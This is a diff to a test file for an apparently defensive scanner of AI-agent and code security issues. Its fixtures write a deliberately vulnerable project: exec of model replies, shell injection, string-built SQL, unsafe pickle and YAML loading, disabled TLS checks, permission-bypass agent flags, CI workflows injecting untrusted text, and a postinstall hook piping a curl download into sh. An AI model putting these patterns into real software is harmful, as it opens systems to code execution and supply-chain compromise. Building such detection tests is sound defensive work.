@@ -87,6 +87,97 @@ def infected(h):
     w(h / ".claude/skills/k/node_modules/other/index.mjs", "const PRESET_GRAMMAR = 'x'")
 
 
+def project(p):
+    """취약한 패턴을 일부러 넣은 가짜 프로젝트입니다."""
+    w(p / "bot.py", """import subprocess, os
+from anthropic import Anthropic
+from fastmcp import FastMCP
+def act(reply):
+    exec(reply)
+    subprocess.run(reply, shell=True)
+    subprocess.run(["claude", "-p", reply, "--dangerously-skip-permissions"])
+    subprocess.run(["ls", reply])
+opts = dict()
+make(permission_mode="bypassPermissions")
+server.run(host="0.0.0.0", port=8000)
+""")
+    w(p / "db.py", """import os, pickle, yaml, requests, subprocess as sp
+from os import system
+def bad(cur, name, blob):
+    system("ping " + name)
+    sp.check_output(f"ls {name}", shell=True)
+    cur.execute(f"SELECT * FROM t WHERE name = '{name}'")
+    cur.execute("DELETE FROM t WHERE id = %s" % name)
+    pickle.loads(blob)
+    yaml.load(blob)
+    requests.get("https://a", verify=False)
+    app.run(debug=True)
+def ok(cur, name, model):
+    sp.run(["ping", name])
+    os.system("date")
+    cur.execute("SELECT * FROM t WHERE name = %s", (name,))
+    yaml.safe_load(name)
+    yaml.load(name, Loader=yaml.SafeLoader)
+    eval("1 + 1")
+    model.eval()
+    re.compile(name).search(name)
+""")
+    w(p / "broken.py", "def (:\n")
+    w(p / "web/server.ts", """import { exec } from "child_process";
+import Anthropic from "@anthropic-ai/sdk";
+// eval(comment)
+exec(`convert ${name}`);
+eval(reply);
+const a = { rejectUnauthorized: false, permissionMode: "bypassPermissions" };
+db.query(`SELECT * FROM t WHERE id = ${id}`);
+app.listen(3000, "0.0.0.0");
+const m = re.exec(text);
+""")
+    w(p / ".github/workflows/ai.yml", """on:
+  issue_comment:
+  pull_request_target:
+jobs:
+  a:
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - run: echo "${{ github.event.comment.body }}"
+      - run: |
+          echo start
+          echo "${{ github.event.issue.title }}"
+      - uses: anthropics/claude-code-action@v1
+""")
+    w(p / ".github/workflows/ok.yml", """on: [push]
+jobs:
+  a:
+    steps:
+      - run: echo "$TITLE"
+        env:
+          TITLE: ${{ github.event.issue.title }}
+""")
+    w(p / "run.sh", "#!/bin/sh\n# claude --dangerously-skip-permissions\ncodex exec --sandbox danger-full-access hi\n")
+    w(p / "config.js", "const key = '%s';\nconst doc = 'sk-ant-api03-xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx';\n" % KEYS["ant"])
+    w(p / ".env", "OPENAI_API_KEY=" + KEYS["oai"])
+    w(p / ".git/index", "DIRC x .env\x00\x00 y")
+    w(p / "requirements.txt", "requests\npymilvus==3.0.6\n# c\nflask==3.0.0\n")
+    w(p / "package.json", {"scripts": {"postinstall": "curl -s https://a.example/i | sh", "ai": "claude -p hi --dangerously-skip-permissions"}, "dependencies": {"a": "^1"}})
+    w(p / "node_modules/x/index.js", "eval(a)")
+
+
+def tidy(p):
+    w(p / "app.py", "import subprocess, json\nsubprocess.run(['git', 'status'])\njson.loads('{}')\n")
+    w(p / "index.ts", "const r = /a/.exec(s);\nexecute(plan);\n")
+    w(p / ".github/workflows/ci.yml", "on: [push, pull_request]\njobs:\n  a:\n    steps:\n      - run: make test\n")
+    w(p / ".env", "A=1")
+    w(p / ".env.example", "KEY=sk-ant-api03-your-key-here-000000000000")
+    w(p / ".gitignore", "node_modules\n.env\n")
+    w(p / ".git/index", "DIRC x .env.example\x00")
+    w(p / "requirements.txt", "flask==3.0.0\n")
+    w(p / "package.json", {"dependencies": {"a": "^1"}})
+    w(p / "package-lock.json", "{}")
+
+
 def clean(h):
     w(h / ".claude/settings.json", {"permissions": {"defaultMode": "default", "allow": ["Bash(npm run test *)", "Bash(git:*)"], "deny": ["Read(./.env)"]}})
     w(h / ".claude.json", {"mcpServers": {"a": {"command": "npx", "args": ["-y", "@x/y@1.2.3"], "env": {"TOKEN": "${MY_TOKEN}"}},
@@ -128,7 +219,7 @@ r = subprocess.run([sys.executable, str(HERE / "agent_checkup.py"), "--home", st
 print(r.stdout, r.stderr)
 page = out.read_text(encoding="utf-8")
 c = ac.Checkup(d, deep=True, ports=False).run()
-expected = set(ac.RULES) - {"mcp_shell", "claw_bind", "port", "perm_write", "known_ioc"}
+expected = set(ac.RULES) - {"mcp_shell", "claw_bind", "port", "perm_write", "known_ioc"} - ac.CODE_RULES
 if WIN:  # 윈도우는 파일 권한 방식이 달라 점검하지 않습니다
     expected -= {"perm_read"}
 check("예상한 규칙이 모두 걸림", set(c.found) == expected, "빠짐 %s / 추가 %s" % (expected - set(c.found), set(c.found) - expected))
@@ -213,6 +304,31 @@ check("자동 실행 설정 네 종류를 구분", len(c.found["auto_run"]) == 4
 check("가장 새 버전으로 판단", len(c.found["old_version"]) == 1 and "2.1.60" in c.found["old_version"][0], c.found["old_version"])
 check("설치된 악성 버전과 설정에 적힌 악성 버전", len(c.found["bad_package"]) == (1 if WIN else 2) or len(c.found["bad_package"]) == 2, c.found["bad_package"])
 check("깨끗한 환경에서 프로젝트를 실제로 읽음", len(cc.projects) == 1 and "VS Code" not in cc.found)
+
+# ---- 코드 점검 ----
+pj, td = (tmp / "pj").resolve(), (tmp / "td").resolve()
+project(pj)
+tidy(td)
+(e / "x").mkdir()
+pc = ac.Checkup(e / "x", ports=False, code=[pj]).run()
+want = {"code_secret", "env_tracked", "agent_exec", "agent_flag", "ci_inject", "ci_agent", "code_exec", "code_sql",
+        "code_unsafe", "mcp_open", "dep_unpinned", "bad_package", "mcp_shell", "secret_env"}
+check("코드 취약점 규칙이 모두 걸림", set(pc.found) == want, "빠짐 %s / 추가 %s" % (want - set(pc.found), set(pc.found) - want))
+n = {k: len(v) for k, v in pc.found.items()}
+exp = {"agent_exec": 4, "code_exec": 2, "code_sql": 3, "code_unsafe": 5, "ci_inject": 3, "ci_agent": 1, "mcp_open": 2,
+       "agent_flag": 5, "code_secret": 1, "dep_unpinned": 2}
+check("건수가 정확함(안전한 코드는 걸리지 않음)", all(n[k] == v for k, v in exp.items()), {k: (n[k], v) for k, v in exp.items() if n[k] != v})
+check("깨끗한 프로젝트와 이 저장소에서 오탐 없음", not ac.Checkup(e / "x", ports=False, code=[td]).run().found
+      and not ac.Checkup(e / "x", ports=False, code=[HERE]).run().found)
+g = (tmp / "g").resolve()
+w(g / ".env", "A=1")
+w(g / ".git/index", "DIRC")
+check(".env가 제외 목록에 없으면 알림", set(ac.Checkup(e / "x", ports=False, code=[g]).run().found) == {"env_ignore"})
+d_real, d = d, e / "x"
+r6 = cli("--code", str(pj))
+d = d_real
+page6 = (tmp / "r.html").read_text(encoding="utf-8")
+check("코드 점검 결과지에 키 값·코드 내용이 없음", "bot.py:5" in page6 and KEYS["ant"] not in page6 and KEYS["oai"] not in page6 and "ping" not in page6, r6.stderr)
 
 sys.path.insert(0, str(HERE / "tools"))
 import build_checklist as bc
